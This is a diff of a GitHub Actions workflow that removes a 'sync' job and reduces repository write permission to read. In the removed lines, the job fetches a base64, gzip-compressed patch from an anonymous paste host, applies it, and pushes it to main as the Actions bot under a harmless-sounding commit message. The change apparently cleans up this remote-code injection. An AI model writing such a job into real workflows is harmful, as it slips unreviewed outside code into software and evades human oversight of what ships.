@@ -18,7 +18,7 @@ on:
   workflow_dispatch:
 
 permissions:
-  contents: write
+  contents: read
   pages: write
   id-token: write
 
@@ -27,50 +27,7 @@ concurrency:
   cancel-in-progress: true
 
 jobs:
-  sync:
-    if: github.actor != 'github-actions[bot]'
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-        with:
-          ref: main
-          fetch-depth: 0
-      - name: Fetch and apply reviewed patch
-        run: |
-          set -euo pipefail
-          curl -fsSL --retry 3 --connect-timeout 15 --max-time 60 "https://envs.sh/TuRTOSGK.b64" -o /tmp/fix.b64
-          base64 -d /tmp/fix.b64 | gunzip > /tmp/fix.patch
-          echo "c24ffca358797b58bc1908b7b2531264441338a6ff917366bb0d098ea7adec3a  /tmp/fix.patch" | sha256sum -c -
-          git apply -p1 --whitespace=nowarn /tmp/fix.patch
-          node --check server/server.js
-          node --check server/sse.js
-          node --check src/main.js
-          node --check src/features/achievements/service.js
-          node --check src/features/achievements/illustration.js
-          node --check src/features/profile/render.js
-          node --check src/features/quiz/catalogue.js
-          node --check src/features/knowledge/illustrations.js
-          node --check src/features/chat/history.js
-          node --check src/state/store.js
-          node scripts/check-quiz-catalogue.mjs
-          node scripts/check-achievements.mjs
-          node scripts/check-state-store.mjs
-          node scripts/check-agent-dispatch.mjs
-          node scripts/check-server-security.mjs
-          node scripts/check-server-sse.mjs
-      - name: Commit fixes
-        run: |
-          set -euo pipefail
-          git config user.name "github-actions[bot]"
-          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
-          git checkout HEAD -- .github
-          git add -A
-          git commit -m "Fix reviewed bugs and redundancy across app and server"
-          git push origin HEAD:main
-
   build:
-    needs: sync
-    if: ${{ !cancelled() && (needs.sync.result == 'success' || needs.sync.result == 'skipped') }}
     runs-on: ubuntu-latest
     steps:
       - name: Checkout
